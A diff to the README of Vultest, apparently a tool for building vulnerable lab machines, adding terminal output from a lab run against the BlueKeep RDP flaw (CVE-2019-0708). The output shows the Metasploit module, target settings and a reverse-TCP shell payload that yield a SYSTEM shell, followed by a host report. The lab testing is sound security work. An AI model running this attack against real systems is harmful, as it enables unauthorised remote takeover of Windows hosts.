@@ -178,7 +178,215 @@ Vultest Report
 ```
 
 ### Remote attack, CVE-2019-0708 as an example
-![Remote attack, CVE-2019-0708](https://user-images.githubusercontent.com/19908215/74097722-fea74d00-4b52-11ea-92d5-2fe7d67b340a.png)
+```
+❯ ./vultest --cve CVE-2019-0708 --attack_user root --attack_passwd toor --attack_host 192.168.57.77 --dir /Users/redsloop/SimpleVulenv --destroy yes
+ __  __     __  __      __         ______    ____       ____        ______
+/\ \/\ \   /\ \/\ \    /\ \       /\__  _\  /\  _`\    /\  _`\     /\__  _\
+\ \ \ \ \  \ \ \ \ \   \ \ \      \/_/\ \/  \ \ \_\_\  \ \,\_\_\   \/_/\ \/
+ \ \ \ \ \  \ \ \ \ \   \ \ \  __    \ \ \   \ \  _\_   \/_\__ \      \ \ \
+  \ \ \_/ \  \ \ \_\ \   \ \ \_\ \    \ \ \   \ \ \_\ \   /\ \_\ \     \ \ \
+   \ `\___/   \ \_____\   \ \____/     \ \_\   \ \____/   \ `\____\     \ \_\
+    `\/__/     \/_____/    \/___/       \/_/    \/___/     \/_____/      \/_/
+
+
+Vulnerability environment list
++--+-----------+
+|id|vulenv name|
++--+-----------+
+|1 |BlueKeep   |
++--+-----------+
+Select an id for testing vulnerability envrionment? BlueKeep
+[*] Create vulnerability environment
+Please, you select a vagrant image below:
+  OS name: windows
+  OS version: 7
+Vagrant box list in your machine
++--+------------------------+-----------+
+|id|box name                |box version|
++--+------------------------+-----------+
+|1 |bento/centos-6.6        |2.1.0      |
+|2 |redsloop/CentOS-6.5     |1.0        |
+|3 |redsloop/CentOS-6.8     |1.0        |
+|4 |redsloop/CentOS-7.0.1406|1.0        |
+|5 |redsloop/CentOS-7.1.1503|1.0        |
+|6 |redsloop/CentOS-7.2.1511|1.0        |
+|7 |redsloop/CentOS-7.3.1611|1.0        |
+|8 |redsloop/CentOS-7.4.1708|1.0        |
+|9 |redsloop/CentOS-7.5.1804|1.0        |
+|10|redsloop/ubuntu-14.04.0 |3.0        |
+|11|redsloop/ubuntu-14.04.1 |3.0        |
+|12|redsloop/ubuntu-14.04.2 |3.0        |
+|13|redsloop/ubuntu-14.04.3 |3.0        |
+|14|redsloop/ubuntu-14.04.4 |3.0        |
+|15|redsloop/ubuntu-16.04.1 |3.0        |
+|16|redsloop/ubuntu-16.04.2 |3.0        |
+|17|redsloop/ubuntu-16.04.3 |3.0        |
+|18|redsloop/ubuntu-16.04.4 |3.0        |
+|19|redsloop/ubuntu-18.04.0 |2.0        |
+|20|redsloop/ubuntu-18.04.1 |2.0        |
+|21|windows7-x64            |0          |
++--+------------------------+-----------+
+Select an id for testing vagrant image? windows7-x64:0
+[+] Start up
+If you start the attack, puress ENTER key
+[+] Metasploit server
+[*] Exploit attack
+[+] exploit/windows/rdp/cve_2019_0708_bluekeep_rce
+[*] Brake into target machine
+whoami
+whoami
+nt authority\system
+
+C:\Windows\system32>exit
+Vultest Report
+
+  Target Host
+
+    Vulnerable Software
+    ● Name: windows
+    ● Version: 7
+    ● Build Version: 10.0.14409.1005
+
+    IP Infomation
+
+      Network Adapter: イーサネット アダプター ローカル エリア接続 2
+      ● IPv4: 192.168.177.177
+      ● IPv6: fe80::752a:abb8:162:5e29%18
+
+      Network Adapter: イーサネット アダプター ローカル エリア接続
+      ● IPv4: 10.0.2.15
+      ● IPv6: fe80::4cb3:f3a1:6e08:33f0%11
+
+    Port
+    ● 135/TCP
+    ● 445/TCP
+    ● 554/TCP
+    ● 2869/TCP
+    ● 3389/TCP
+    ● 5357/TCP
+    ● 5985/TCP
+    ● 5986/TCP
+    ● 10243/TCP
+    ● 47001/TCP
+    ● 49152/TCP
+    ● 49153/TCP
+    ● 49154/TCP
+    ● 49155/TCP
+    ● 49158/TCP
+    ● 139/TCP
+    ● 49172/TCP(2869)
+    ● 3702/UDP(49172)
+    ● 5004/UDP(3702)
+    ● 5005/UDP(5004)
+    ● 5355/UDP(5005)
+    ● 49398/UDP(5355)
+    ● 137/UDP(49398)
+    ● 138/UDP(137)
+    ● 1900/UDP(138)
+    ● 60599/UDP(1900)
+    ● 60600/UDP(1900)
+    ● 60598/UDP(1900)
+    ● 49399/UDP(5355)
+    ● 60597/UDP(1900)
+    ● 60596/UDP(1900)
+    ● 60595/UDP(1900)
+
+    Services
+    ● AeLookupSvc
+    ● AudioEndpointBu…
+    ● AudioSrv
+    ● BFE
+    ● BITS
+    ● Browser
+    ● CertPropSvc
+    ● clr_optimizatio…
+    ● clr_optimizatio…
+    ● CryptSvc
+    ● CscService
+    ● DcomLaunch
+    ● Dhcp
+    ● Dnscache
+    ● DPS
+    ● eventlog
+    ● EventSystem
+    ● FDResPub
+    ● FontCache
+    ● gpsvc
+    ● iphlpsvc
+    ● KeyIso
+    ● LanmanServer
+    ● LanmanWorkstation
+    ● lmhosts
+    ● MMCSS
+    ● MpsSvc
+    ● netprofm
+    ● NlaSvc
+    ● nsi
+    ● PcaSvc
+    ● PlugPlay
+    ● PolicyAgent
+    ● Power
+    ● ProfSvc
+    ● RpcEptMapper
+    ● RpcSs
+    ● SamSs
+    ● Schedule
+    ● SENS
+    ● SessionEnv
+    ● ShellHWDetection
+    ● sppsvc
+    ● SSDPSRV
+    ● SysMain
+    ● TermService
+    ● Themes
+    ● TrkWks
+    ● UmRdpService
+    ● upnphost
+    ● UxSms
+    ● VBoxService
+    ● WdiServiceHost
+    ● WdiSystemHost
+    ● WerSvc
+    ● WinDefend
+    ● WinHttpAutoProx…
+    ● Winmgmt
+    ● WinRM
+    ● WMPNetworkSvc
+    ● wscsvc
+    ● WSearch
+    ● wuauserv
+
+  Attack Method
+
+      Module Name : exploit/windows/rdp/cve_2019_0708_bluekeep_rce
+      ● TARGET : 2
+      ● RHOSTS : 192.168.177.177
+      ● PAYLOAD : windows/x64/shell/reverse_tcp
+
+  Vulnerability
+
+    CVE Description
+    ┃  A remote code execution vulnerability exists in Remote Desktop Services formerly known as Terminal Services
+    ┃  when an unauthenticated attacker connects to the target system using RDP and sends specially crafted
+    ┃  requests, aka
+    ┃  ‘Remote Desktop Services Remote Code Execution Vulnerability’.
+
+    Affect Software Version (CPE)
+    ● cpe:2.3:o:microsoft:windows_7:-:sp1:*:*:*:*:*:*
+    ● cpe:2.3:o:microsoft:windows_server_2003:-:sp2:*:*:*:*:x64:*
+    ● cpe:2.3:o:microsoft:windows_server_2003:-:sp2:*:*:*:*:x86:*
+    ● cpe:2.3:o:microsoft:windows_server_2003:r2:sp2:*:*:*:*:*:*
+    ● cpe:2.3:o:microsoft:windows_server_2008:-:sp2:*:*:*:*:*:*
+    ● cpe:2.3:o:microsoft:windows_server_2008:r2:sp1:*:*:*:*:itanium:*
+    ● cpe:2.3:o:microsoft:windows_server_2008:r2:sp1:*:*:*:*:x64:*
+    ● cpe:2.3:o:microsoft:windows_vista:-:sp2:*:*:*:*:*:*
+    ● cpe:2.3:o:microsoft:windows_xp:-:sp2:*:*:professional:*:x64:*
+    ● cpe:2.3:o:microsoft:windows_xp:-:sp3:*:*:*:*:x86:*
+
+[+] Destroy vulnerable environment
+[+] Destroy test_dir(/Users/redsloop/SimpleVulenv)
+[*] Delete the vulnerable environment for CVE-2019-0708
+```
 
 ***
 
